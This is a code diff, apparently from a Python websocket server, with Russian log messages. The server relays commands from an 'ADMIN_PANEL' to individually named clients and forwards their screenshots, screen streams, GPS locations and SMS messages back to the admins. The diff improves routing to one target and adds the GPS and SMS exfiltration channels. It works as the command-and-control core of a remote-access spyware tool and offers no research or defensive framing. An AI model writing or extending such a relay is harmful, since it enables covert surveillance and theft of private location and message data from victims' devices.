@@ -2,7 +2,7 @@ import asyncio
 import websockets
 import os
 
-clients = set()
+clients = {}  # {websocket: name}
 admins = set()
 
 async def handler(websocket):
@@ -10,41 +10,36 @@ async def handler(websocket):
     client_name = None
     try:
         init_data = await websocket.recv()
-        
-        if init_data == "ADMIN_PANEL":
+        init_str = str(init_data)
+
+        if init_str == "ADMIN_PANEL":
             role = "admin"
             admins.add(websocket)
-            print("[+] Подключилась панель управления (Админ)")
-            # Отправляем админу список уже подключенных клиентов
-            for c in clients:
-                await websocket.send(f"CONNECTED:{c}")
+            print("[+] Подключилась панель управления")
+            for name in clients.values():
+                await websocket.send(f"CONNECTED:{name}")
         else:
             role = "client"
-            client_name = init_data
-            clients.add(websocket)
+            client_name = init_str
+            clients[websocket] = client_name
             print(f"[+] Подключился клиент: {client_name}")
-            # Оповещаем всех админов о новом клиенте
             for a in admins:
                 await a.send(f"CONNECTED:{client_name}")
 
         async for message in websocket:
             if role == "admin" and message.startswith("CMD:"):
-                # Формат: CMD:ИмяКлиента:КОМАНДА
                 parts = message.split(":", 2)
                 if len(parts) == 3:
                     target_name = parts[1]
                     command = parts[2]
-                    # Ищем нужного клиента и отправляем ему команду
-                    for c in clients:
-                        # (В реальности нужно хранить соответствие сокета и имени, 
-                        # но для простоты шлем всем, они проигнорируют)
-                        try:
-                            await c.send(command)
-                        except:
-                            pass
+                    for ws, name in clients.items():
+                        if name == target_name:
+                            try:
+                                await ws.send(command)
+                            except:
+                                pass
             elif role == "client":
-                if message.startswith("SCREENSHOT:") or message.startswith("STREAM:"):
-                    # Пересылаем скрины админам (если нужно)
+                if message.startswith("SCREENSHOT:") or message.startswith("STREAM:") or message.startswith("GPS:") or message.startswith("SMS:"):
                     for a in admins:
                         await a.send(message)
                 elif message == "PING":
@@ -55,10 +50,8 @@ async def handler(websocket):
     finally:
         if role == "admin" and websocket in admins:
             admins.remove(websocket)
-            print("[-] Панель отключилась")
         elif role == "client" and websocket in clients:
-            clients.remove(websocket)
-            print(f"[-] Клиент {client_name} отключился")
+            del clients[websocket]
             for a in admins:
                 await a.send(f"DISCONNECTED:{client_name}")
 
